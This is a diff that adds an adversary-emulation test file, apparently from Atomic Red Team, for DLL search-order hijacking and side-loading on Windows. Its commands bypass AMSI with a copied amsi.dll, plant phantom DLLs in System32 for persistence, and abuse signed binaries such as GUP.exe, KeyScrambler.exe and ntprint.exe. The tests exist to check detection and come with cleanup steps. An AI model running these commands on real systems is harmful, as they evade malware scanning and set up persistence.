@@ -1,0 +1,195 @@
+technique_id: T1574.001
+name: 'Hijack Execution Flow: DLL'
+platform: windows
+tests:
+- name: DLL Search Order Hijacking - amsi.dll
+  description: 'Adversaries can take advantage of insecure library loading by PowerShell
+    to load a vulnerable version of amsi.dll in order to bypass AMSI (Anti-Malware
+    Scanning Interface)
+
+    https://enigma0x3.net/2017/07/19/bypassing-amsi-via-com-server-hijacking/
+
+
+    Upon successful execution, powershell.exe will be copied and renamed to updater.exe
+    and load amsi.dll from a non-standard path.'
+  command: 'copy %windir%\System32\windowspowershell\v1.0\powershell.exe %APPDATA%\updater.exe
+
+    copy %windir%\System32\amsi.dll %APPDATA%\amsi.dll
+
+    %APPDATA%\updater.exe -Command exit
+
+    '
+  cleanup: 'del %APPDATA%\updater.exe >nul 2>&1
+
+    del %APPDATA%\amsi.dll >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Phantom Dll Hijacking - WinAppXRT.dll
+  description: ".NET components (a couple of DLLs loaded anytime .NET apps are executed)\
+    \ when they are loaded they look for an environment variable called APPX_PROCESS\n\
+    Setting the environmental variable and dropping the phantom WinAppXRT.dll in e.g.\
+    \ c:\\windows\\system32 (or any other location accessible via PATH) will ensure\
+    \ the \nWinAppXRT.dll is loaded everytime user launches an application using .NET.\n\
+    \nUpon successful execution, amsi.dll will be copied and renamed to WinAppXRT.dll\
+    \ and then WinAppXRT.dll will be copied to system32 folder for loading during\
+    \ execution of any .NET application."
+  command: 'copy %windir%\System32\amsi.dll %APPDATA%\amsi.dll
+
+    ren %APPDATA%\amsi.dll WinAppXRT.dll
+
+    copy %APPDATA%\WinAppXRT.dll %windir%\System32\WinAppXRT.dll
+
+    reg add "HKEY_CURRENT_USER\Environment" /v APPX_PROCESS /t REG_EXPAND_SZ /d "1"
+    /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Environment" /v APPX_PROCESS /f
+
+    del %windir%\System32\WinAppXRT.dll
+
+    del %APPDATA%\WinAppXRT.dll
+
+    '
+  input_arguments: {}
+- name: Phantom Dll Hijacking - ualapi.dll
+  description: 'Re-starting the Print Spooler service leads to C:\Windows\System32\ualapi.dll
+    being loaded
+
+    A malicious ualapi.dll placed in the System32 directory will lead to its execution
+    whenever the system starts
+
+
+    Upon successful execution, amsi.dll will be copied and renamed to ualapi.dll and
+    then ualapi.dll will be copied to system32 folder for loading during system restart.
+
+    Print Spooler service is also configured to auto start. Reboot of system is required'
+  command: 'copy %windir%\System32\amsi.dll %APPDATA%\amsi.dll
+
+    ren %APPDATA%\amsi.dll ualapi.dll
+
+    copy %APPDATA%\ualapi.dll %windir%\System32\ualapi.dll
+
+    sc config Spooler start=auto
+
+    '
+  cleanup: 'del %windir%\System32\ualapi.dll
+
+    del %APPDATA%\ualapi.dll
+
+    '
+  input_arguments: {}
+- name: DLL Side-Loading using the Notepad++ GUP.exe binary
+  description: 'GUP is an open source signed binary used by Notepad++ for software
+    updates, and is vulnerable to DLL Side-Loading, thus enabling the libcurl dll
+    to be loaded.
+
+    Upon execution, calc.exe will be opened.'
+  command: '"#{gup_executable}"
+
+    '
+  cleanup: 'taskkill /F /IM #{process_name} >nul 2>&1
+
+    '
+  input_arguments:
+    process_name:
+      description: Name of the created process
+      type: string
+      default: calculator.exe
+    gup_executable:
+      description: GUP is an open source signed binary used by Notepad++ for software
+        updates
+      type: path
+      default: PathToAtomicsFolder\T1574.002\bin\GUP.exe
+- name: DLL Side-Loading using the dotnet startup hook environment variable
+  description: Utilizing the dotnet_startup_hooks environment variable, this method
+    allows for registering a global method in an assembly that will be executed whenever
+    a .net core application is started. This unlocks a whole range of scenarios, from
+    injecting a profiler to tweaking a static context in a given environment. [blog
+    post](https://medium.com/criteo-engineering/c-have-some-fun-with-net-core-startup-hooks-498b9ad001e1)
+  command: 'set DOTNET_STARTUP_HOOKS="#{preloader_dll}"
+
+    dotnet -h > nul
+
+    echo.
+
+    '
+  cleanup: 'taskkill /F /IM #{process_name} >nul 2>&1
+
+    '
+  input_arguments:
+    process_name:
+      description: Name of the created process
+      type: string
+      default: calculator.exe
+    preloader_dll:
+      description: library for interfacing with the dotnet framework
+      type: path
+      default: PathToAtomicsFolder\T1574.002\bin\preloader.dll
+- name: DLL Search Order Hijacking,DLL Sideloading Of KeyScramblerIE.DLL Via KeyScrambler.EXE
+  description: Various threat actors and malware have been found side loading a masqueraded
+    "KeyScramblerIE.dll" through "KeyScrambler.exe", which can load further executables
+    embedded in modified KeyScramblerIE.dll file.
+  command: 'Write-Host 1.Downloading KeyScrambler from official website to temp directory
+
+    Invoke-WebRequest -Uri "https://download.qfxsoftware.com/download/latest/KeyScrambler_Setup.exe"
+    -OutFile $env:Temp\KeyScrambler_Setup.exe
+
+    Write-Host 2.Installing KeyScrambler with KeyScrambler_Setup.exe from temp directory
+
+    Start-Process -FilePath $env:Temp\KeyScrambler_Setup.exe -ArgumentList /S -Wait
+
+    Write-Host 3.Copying KeyScrambler.exe to temp folder,to avoid permission issues,
+    which calls KeyScramblerIE.dll in CWD i.e. temp
+
+    Copy-Item "C:\Program Files (x86)\KeyScrambler\KeyScrambler.exe" -Destination
+    $env:TEMP\KeyScrambler.exe
+
+    Write-Host 4.Executing KeyScrambler.exe, you should see a popup of missing KeyScramblerIE.dll,
+    you can close this popup
+
+    Start-Process -FilePath $env:Temp\KeyScrambler.exe
+
+    Write-Host 5.A modified KeyScramblerIE.dll can be copied to temp, which can be
+    misused by Attacker'
+  cleanup: 'Write-Host 1.Kindly close the popup window asking for KeyScramblerIE.dll
+    ,so that it gets deleted.
+
+
+    Remove-Item -Path $env:Temp\KeyScrambler_Setup.exe
+
+    Start-Process -FilePath "C:\Program Files (x86)\KeyScrambler\Uninstall.exe" -ArgumentList
+    /S -Wait
+
+    Remove-Item -Path $env:Temp\KeyScrambler.exe
+
+    Write-Host 2.KeyScrambler cleanup completed successfully.'
+  input_arguments: {}
+- name: DLL Search Order Hijacking - ntprint
+  description: 'This technique abuses the legitimate, Microsoft-signed ntprint.exe
+    as a living-off-the-land loader by copying it out of C:\Windows\System32 into
+    a user-controlled directory and launching it with the next command-line PSetupElevatedLegacyPrintDriverInstallW,
+    which causes the process to attempt to load ntprint.dll; due to Windows DLL search
+    behavior, placing a malicious ntprint.dll in the same directory results in that
+    DLL being loaded alongside the trusted binary, providing code execution inside
+    a seemingly benign Windows component and blending activity under a signed process
+    name (a classic DLL sideloading/search-order hijack pattern)
+
+    Reference: https://www.hexacorn.com/blog/2025/10/06/ntprint-exe-lolbin/'
+  command: 'mkdir "%USERPROFILE%\atomic"
+
+    cd "%USERPROFILE%\atomic"
+
+    copy "#{ntprint_dll_file}" .
+
+    copy /y C:\Windows\System32\ntprint.exe .
+
+    ntprint.exe PSetupElevatedLegacyPrintDriverInstallW {}'
+  cleanup: 'cd "%USERPROFILE%"
+
+    rmdir /s /q "%USERPROFILE%\atomic"'
+  input_arguments:
+    ntprint_dll_file:
+      type: path
+      default: PathToAtomicsFolder\T1574.001\bin\ntprint.dll
+      description: ntprint.dll custom
